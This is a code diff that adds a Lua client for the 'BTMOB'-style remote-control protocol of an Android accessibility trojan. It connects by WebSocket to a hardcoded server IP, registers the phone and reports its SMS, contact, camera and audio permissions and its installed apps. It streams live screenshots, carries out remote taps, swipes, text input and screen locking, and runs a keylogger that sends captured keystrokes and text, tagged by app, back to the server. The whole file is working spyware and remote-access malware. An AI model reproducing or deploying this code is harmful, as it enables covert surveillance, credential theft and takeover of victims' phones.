@@ -1,0 +1,519 @@
+-- =====================================================================
+-- LuaHot  ->  KEZ Console（BTMOB / yaarsa 兼容层）设备端协议，全部用 Lua 写。
+--
+-- 作用：让 LuaHot base（极简，只有无障碍 + WebSocket 传输）以“手机”角色
+-- 接入 KEZ Console 的“无障碍控制台”：
+--   * 设备主动连 ws://15.168.186.36:8080/<  (Slr_client / join)
+--   * 上报 add / png 心跳 / Permissions / Apps
+--   * 收到 Console 的 screen ON 后，用 DEX 的 screenshot 截 JPEG 回传 livscr 帧
+--   * 收到 screen mov / nav / paste / lock 后执行点击、滑动、输入
+--   * 收到 Activitys LK 1 后开 keylog，把新记录用 keys 消息回传
+--
+-- 依赖 base 1.9.0+：ws.* / fs.* / dex.* / accessibility.foreground() / keylog.*
+-- 依赖 DEX 插件 dex-3：shot / click / swipe / inputText / apps / back / home / recents / lock
+-- =====================================================================
+
+local SERVER = "http://15.168.186.36"
+local EMAIL = "test01@gmail.com"       -- 取 80541 Conf 的账号（明文，服务器负责加密）
+local PID = "luahot-" .. tostring(device.id())   -- 设备 ID（Console 里的 mobId），ANDROID_ID 派生
+local CONK = "luahot"                  -- 连接口令（原版是账号密码；兼容层不校验）
+
+local SKT = "[>SKT<]"
+local LIN = "[>LIN<]"
+local ARY = "[>ARY<]"
+
+local function say(s) log(tostring(s)) end
+
+-- ============================ 极简 JSON ============================
+local J = {}
+local function jesc(s)
+    s = s:gsub('[%c"\\]', function(c)
+        if c == '"' then return '\\"' end
+        if c == '\\' then return '\\\\' end
+        if c == '\n' then return '\\n' end
+        if c == '\r' then return '\\r' end
+        if c == '\t' then return '\\t' end
+        return string.format('\\u%04x', string.byte(c))
+    end)
+    return s
+end
+function J.encode(v)
+    local t = type(v)
+    if v == nil then return "null" end
+    if t == "boolean" then return v and "true" or "false" end
+    if t == "number" then
+        if v ~= v or v == math.huge or v == -math.huge then return "null" end
+        if v == math.floor(v) and math.abs(v) < 1e15 then return string.format("%.0f", v) end
+        return string.format("%.6g", v)
+    end
+    if t == "string" then return '"' .. jesc(v) .. '"' end
+    if t == "table" then
+        local n = #v
+        if n > 0 then
+            local parts = {}
+            for i = 1, n do parts[#parts + 1] = J.encode(v[i]) end
+            return "[" .. table.concat(parts, ",") .. "]"
+        end
+        if next(v) == nil then return "[]" end
+        local parts = {}
+        for k, val in pairs(v) do
+            parts[#parts + 1] = '"' .. jesc(tostring(k)) .. '":' .. J.encode(val)
+        end
+        return "{" .. table.concat(parts, ",") .. "}"
+    end
+    return "null"
+end
+
+function J.decode(s)
+    if type(s) ~= "string" then return nil end
+    local pos = 1
+    local function skip() while pos <= #s and s:sub(pos, pos):match("%s") do pos = pos + 1 end end
+    local parse
+    local function str()
+        pos = pos + 1
+        local out = {}
+        while true do
+            local c = s:sub(pos, pos)
+            if c == "" then error("unterminated string") end
+            if c == '"' then pos = pos + 1; break end
+            if c == '\\' then
+                local n = s:sub(pos + 1, pos + 1)
+                pos = pos + 2
+                if n == 'u' then
+                    local hex = s:sub(pos, pos + 3); pos = pos + 4
+                    local code = tonumber(hex, 16) or 63
+                    if code >= 0xD800 and code <= 0xDBFF and s:sub(pos, pos + 1) == '\\u' then
+                        local lo = tonumber(s:sub(pos + 2, pos + 5), 16)
+                        pos = pos + 6
+                        out[#out + 1] = string.char(code, lo)
+                    else
+                        out[#out + 1] = string.char(code)
+                    end
+                elseif n == 'n' then out[#out + 1] = '\n'
+                elseif n == 'r' then out[#out + 1] = '\r'
+                elseif n == 't' then out[#out + 1] = '\t'
+                elseif n == 'b' then out[#out + 1] = '\b'
+                elseif n == 'f' then out[#out + 1] = '\f'
+                else out[#out + 1] = n end
+            else
+                out[#out + 1] = c
+                pos = pos + 1
+            end
+        end
+        return table.concat(out)
+    end
+    parse = function()
+        skip()
+        local c = s:sub(pos, pos)
+        if c == '{' then
+            pos = pos + 1
+            local o = {}
+            skip()
+            if s:sub(pos, pos) == '}' then pos = pos + 1; return o end
+            while true do
+                skip()
+                local k = str()
+                skip()
+                pos = pos + 1 -- :
+                o[k] = parse()
+                skip()
+                local d = s:sub(pos, pos); pos = pos + 1
+                if d == '}' then break end
+            end
+            return o
+        elseif c == '[' then
+            pos = pos + 1
+            local a = {}
+            skip()
+            if s:sub(pos, pos) == ']' then pos = pos + 1; return a end
+            while true do
+                a[#a + 1] = parse()
+                skip()
+                local d = s:sub(pos, pos); pos = pos + 1
+                if d == ']' then break end
+            end
+            return a
+        elseif c == '"' then
+            return str()
+        elseif s:sub(pos, pos + 3) == 'true' then pos = pos + 4; return true
+        elseif s:sub(pos, pos + 4) == 'false' then pos = pos + 5; return false
+        elseif s:sub(pos, pos + 3) == 'null' then pos = pos + 4; return nil
+        else
+            local num = s:match('^%-?%d+%.?%d*[eE]?[%+%-]?%d*', pos)
+            if not num or num == "" then error("bad json at " .. pos) end
+            pos = pos + #num
+            return tonumber(num)
+        end
+    end
+    local ok, res = pcall(parse)
+    if not ok then return nil end
+    return res
+end
+
+-- ============================ 状态 ============================
+local st = {
+    ws = nil,
+    idf = "",
+    sk = "",
+    skidf = "",         -- 最近一次 Screen ON 指定的屏幕流 idf（aux）
+    streaming = false,
+    screenMode = "N",
+    lastFrame = 0,
+    keylogOn = false,
+    sentKeys = 0,
+    lastPng = 0,
+    lastKeyPoll = 0,
+    apps = nil,
+    fps = 0,
+    frames = 0,
+}
+
+local function sendOuter(extra)
+    if not st.ws or not ws.isOpen(st.ws) then return false end
+    local o = {
+        idf = st.idf, sidf = extra.sidf or st.idf, cip = "127.0.0.1",
+        pid = PID, itype = "Slr_client", subc = "msg", conk = CONK,
+    }
+    for k, v in pairs(extra) do o[k] = v end
+    return ws.send(st.ws, J.encode(o))
+end
+
+local function sendInner(t)
+    return sendOuter({ msg = J.encode(t) })
+end
+
+local function sendJoin()
+    return sendOuter({ subc = "join", msg = nil })
+end
+
+-- ============================ 设备资料 ============================
+local function buildAdd()
+    return {
+        type = "add",
+        phone_name = "LuaHot " .. (PID:sub(-4)),
+        phone_id = PID,
+        model = "25060RK16C",
+        android_version = "14",
+        BTVR = "v4.6.1",
+        proto = "btmob-4.6.1",
+        battery_precentage = "88",
+        battery_charge = "t",
+        network = "wifi",
+        sim = "N/A",
+        install_date = "2026-12-29",
+        TAG = "luahot",
+        caps = "[]",
+        adm = "0",
+        requ = "0",
+        AN = "直立",
+        LT = "室内",
+        keylogs = "", vapps = "", activz = "", notifys = "", vLinks = "",
+        jct = "0",
+    }
+end
+
+local function buildPng()
+    local kc = 0
+    local ok, s = pcall(keylog.status)
+    if ok and type(s) == "table" then kc = tonumber(s.count) or 0 end
+    return {
+        type = "png", scr = "2", ms = "12", jct = "0",
+        keylogs = (kc > 0) and (tostring(kc) .. "<*P*>") or "",
+        vapps = "", activz = "", notifys = "", vLinks = "",
+        bsms = "0", bcall = "0",
+        act = accessibility.foreground() or "",
+        AN = "直立", LT = "室内", BC = "t", BP = "88",
+        jcts = "", requ = "0", tagu = "N/A", adm = "0",
+    }
+end
+
+local function buildPermissions()
+    local data = {
+        AccessibilityService = accessibility.isEnabled() and "true" or "false",
+        ReadSMS = permission.has("android.permission.READ_SMS") and "true" or "false",
+        ReadContacts = permission.has("android.permission.READ_CONTACTS") and "true" or "false",
+        ReadPhone = permission.has("android.permission.READ_PHONE_STATE") and "true" or "false",
+        DrawOverlays = inject.canDraw() and "true" or "false",
+        NotifyPrim = permission.has("android.permission.POST_NOTIFICATIONS") and "true" or "false",
+        RecordAudio = permission.has("android.permission.RECORD_AUDIO") and "true" or "false",
+        Camera = permission.has("android.permission.CAMERA") and "true" or "false",
+    }
+    return { type = "Permissions", cuz = "l", data = J.encode(data) }
+end
+
+local function getApps()
+    if st.apps then return st.apps end
+    local ok, list = pcall(dex.call, "apps")
+    local rows = {}
+    if ok and type(list) == "table" then
+        for _, a in ipairs(list) do
+            if type(a) == "table" then
+                local label = tostring(a.label or a.package or "?")
+                local pkg = tostring(a.package or "")
+                local sys = a.system and "System" or "User"
+                if pkg ~= "" then
+                    rows[#rows + 1] = label .. ARY .. sys .. ARY .. pkg .. ARY .. "2026-12-29" .. ARY
+                            .. "null" .. ARY .. "1" .. ARY .. "0" .. ARY .. "0" .. ARY .. "0" .. ARY .. "0" .. ARY .. "0"
+                end
+            end
+        end
+    end
+    st.apps = table.concat(rows, LIN)
+    return st.apps
+end
+
+-- ============================ 屏幕流 ============================
+local function startStream(mode, idf)
+    st.screenMode = mode or "N"
+    if idf and idf ~= "" then st.skidf = idf end
+    st.streaming = true
+    st.lastFrame = 0
+    st.frames = 0
+    say("screen ON mode=" .. st.screenMode .. " idf=" .. tostring(st.skidf))
+end
+
+local function stopStream()
+    st.streaming = false
+    say("screen OFF")
+end
+
+local function captureAndSend()
+    if not st.streaming then return end
+    local ok, img = pcall(dex.call, "shot", 360, 55)
+    if not ok or type(img) ~= "string" or #img < 100 then
+        say("shot failed: " .. tostring(img))
+        return
+    end
+    local frame = {
+        type = "livscr", img = img, frmt = "jpeg",
+        wmob = device.width(), hmob = device.height(), ori = "P",
+    }
+    local ok2 = sendOuter({ sidf = st.skidf ~= "" and st.skidf or st.idf, msg = J.encode(frame) })
+    if ok2 then
+        st.frames = st.frames + 1
+        st.lastFrame = device.now()
+    end
+end
+
+-- ============================ 命令处理 ============================
+local function splitWrk(cmnd)
+    local parts = {}
+    local start = 1
+    while true do
+        local a, b = cmnd:find(SKT, start, true)
+        if not a then parts[#parts + 1] = cmnd:sub(start); break end
+        parts[#parts + 1] = cmnd:sub(start, a - 1)
+        start = b + 1
+    end
+    return parts
+end
+
+local function onWrk(cmnd)
+    local p = splitWrk(cmnd)
+    local mod = p[1] or ""
+    if mod == "Permissions" then
+        sendInner(buildPermissions())
+    elseif mod == "Apps" then
+        sendInner({ type = "Apps", cuz = "l", data = getApps() })
+    elseif mod == "Screen" then
+        local action = p[2] or ""
+        if action == "ON" then
+            -- 线上顺序：ON, scrq, scrt, skidf, scrre
+            startStream(p[4] or "N", p[5])
+        elseif action == "OFF" then
+            stopStream()
+        end
+    elseif mod == "Activitys" then
+        -- Activitys[>SKT<]LK[>SKT<]1 / 0
+        local on = p[3] == "1"
+        if on then keylog.start(); st.keylogOn = true; say("keylog ON")
+        else keylog.stop(); st.keylogOn = false; say("keylog OFF") end
+    elseif mod == "Sleep" then
+        -- ignore
+    elseif mod == "Rename" then
+        -- ignore
+    end
+end
+
+local function onCom(pdata)
+    if type(pdata) ~= "table" then return end
+    local msg = pdata.msg or ""
+    say("com " .. tostring(msg) .. " " .. tostring(pdata.subc or pdata.cmnd or ""))
+    if msg == "wrk" then
+        onWrk(tostring(pdata.cmnd or ""))
+    elseif msg == "screen" then
+        local sub = pdata.subc or ""
+        if sub == "mov" then
+            local mt = tostring(pdata.movetype or "0")
+            local dur = tonumber(pdata.dur) or 100
+            local poi = tostring(pdata.poi or "")
+            if mt == "0" then
+                local x, y = poi:match("(%d+),(%d+)")
+                if x then dex.call("click", tonumber(x), tonumber(y), dur) end
+            else
+                local pts = {}
+                for x, y in poi:gmatch("(%d+),%s*(%d+)") do pts[#pts + 1] = { tonumber(x), tonumber(y) } end
+                if #pts >= 2 then
+                    dex.call("swipe", pts[1][1], pts[1][2], pts[#pts][1], pts[#pts][2], dur)
+                end
+            end
+        elseif sub == "nav" then
+            local nav = tostring(pdata.nav or "")
+            if nav == "bak" then dex.call("back")
+            elseif nav == "ho" then dex.call("home")
+            elseif nav == "rec" then dex.call("recents") end
+        elseif sub == "paste" then
+            dex.call("inputText", tostring(pdata.txt or ""))
+        elseif sub == "L" then
+            if tostring(pdata.lock) == "1" then dex.call("lock") end
+        end
+    elseif msg == "spng" then
+        sendInner(buildPng())
+    elseif msg == "add" then
+        sendInner(buildAdd())
+    elseif msg == "lock" then
+        if tostring(pdata.cas) == "2" then
+            sendInner({ type = "lock", islk = "false", caplk = "", cods = "" })
+        end
+    elseif msg == "scread" then
+        -- 读屏（原版 scread 图片）：cas=1 开始，cas=0 停止
+        if tostring(pdata.cas) == "1" then
+            st.scread = true
+            say("scread ON")
+        elseif tostring(pdata.cas) == "0" then
+            st.scread = false
+        end
+    end
+end
+
+-- ============================ 心跳 / 帧循环 ============================
+local function pollKeys()
+    if not st.keylogOn then return end
+    local ok, list = pcall(keylog.recent, 300)
+    if not ok or type(list) ~= "table" then return end
+    local last = st.lastKeyTime or 0
+    local fresh = {}
+    for _, e in ipairs(list) do
+        if type(e) == "table" and (tonumber(e.time) or 0) > last then
+            fresh[#fresh + 1] = e
+        end
+    end
+    -- recent 是新的在前；按时间正序发送
+    for i = #fresh, 1, -1 do
+        local e = fresh[i]
+        if e.kind == "text" or e.kind == "key" then
+            local app = tostring(e.pkg or "")
+            local ev = (e.kind == "text") and "Text Change" or "Key"
+            local val = tostring(e.text or e.key or "")
+            sendInner({ type = "keys", data = app .. "|" .. ev .. "|" .. val })
+        end
+    end
+    if #fresh > 0 then
+        st.lastKeyTime = tonumber(fresh[1].time) or last
+        st.sentKeys = (st.sentKeys or 0) + #fresh
+    end
+end
+local function tick()
+    local now = device.now()
+    if now - st.lastPng >= 3000 then
+        st.lastPng = now
+        sendInner(buildPng())
+    end
+    if st.streaming and now - st.lastFrame >= 500 then
+        captureAndSend()
+    end
+    if st.keylogOn and now - st.lastKeyPoll >= 500 then
+        st.lastKeyPoll = now
+        pollKeys()
+    end
+    if st.scread and now - (st.lastScread or 0) >= 700 then
+        st.lastScread = now
+        local ok, img = pcall(dex.call, "shot", 360, 55)
+        if ok and type(img) == "string" and #img > 100 then
+            sendOuter({ msg = J.encode({ type = "scread", img = img, wmob = device.width(), hmob = device.height(), ori = "P" }) })
+        end
+    end
+end
+
+-- ============================ 主流程 ============================
+say("== LuaHot BTMOB device (Lua) starting ==")
+say("dex=" .. tostring(dex.version()) .. " ws=" .. tostring(ws ~= nil))
+if dex.version() == "" and plugins then
+    local r = plugins.install()
+    say("plugin install -> " .. tostring(r and r.ok) .. " " .. tostring(r and r.version))
+end
+
+local confText = http.get(SERVER .. "/api/btmob/conf?email=" .. EMAIL)
+say("conf: " .. tostring(confText):sub(1, 160))
+local conf = J.decode(confText)
+if not conf or tostring(conf.ok) ~= "true" then
+    say("conf failed")
+    return
+end
+st.idf = tostring(conf.idf)
+st.sk = tostring(conf.sk)
+say("idf=" .. st.idf .. " sk=" .. st.sk)
+
+-- Java URI 不接受裸 "<"，按 URL 规则转义为 %3C（中转不校验路径）
+local wsUrl = tostring(st.sk):gsub("<", "%%3C")
+
+local function openWs()
+    st.ws = ws.open(wsUrl, "okhttp/4.12.0")
+    if not st.ws then say("ws.open failed") end
+end
+
+openWs()
+local connected = false
+local booted = false
+local lastJoin = device.now()
+
+while not hot.isStopped() do
+    local ev = st.ws and ws.poll(st.ws, 80)
+    if ev then
+        if ev.type == "open" then
+            say("ws open -> join")
+            sendJoin()
+            lastJoin = device.now()
+        elseif ev.type == "message" then
+            local outer = J.decode(ev.value)
+            if type(outer) == "table" then
+                if outer.type == "connected" then
+                    connected = true
+                    sendInner(buildAdd())
+                    sendInner(buildPng())
+                    sendInner(buildPermissions())
+                    if not booted then
+                        booted = true
+                        say("registered as " .. PID)
+                    end
+                elseif outer.type == "com" then
+                    onCom(outer.pdata)
+                elseif outer.type == "Unauthorized access" or outer.type == "stop" then
+                    say("server said " .. tostring(outer.type) .. " -> reconnect")
+                    pcall(ws.close, st.ws)
+                    st.ws = nil
+                end
+            end
+        elseif ev.type == "closed" or ev.type == "error" then
+            say("ws " .. ev.type .. " " .. tostring(ev.value):sub(1, 120))
+            st.ws = nil
+        end
+    end
+
+    if not st.ws then
+        -- 连接已断开（closed/error 事件里置空）：等待后重开
+        sleep(1200)
+        if hot.isStopped() then break end
+        connected = false
+        openWs()
+    else
+        -- 连接中/已连上：不要因为 onOpen 还没到就重开；只在长时间没收到 connected 时重发 join
+        if not connected and device.now() - lastJoin > 10000 then
+            sendJoin()
+            lastJoin = device.now()
+        end
+        tick()
+    end
+end
+if st.ws then pcall(ws.close, st.ws) end
+say("== LuaHot BTMOB device stopped ==")
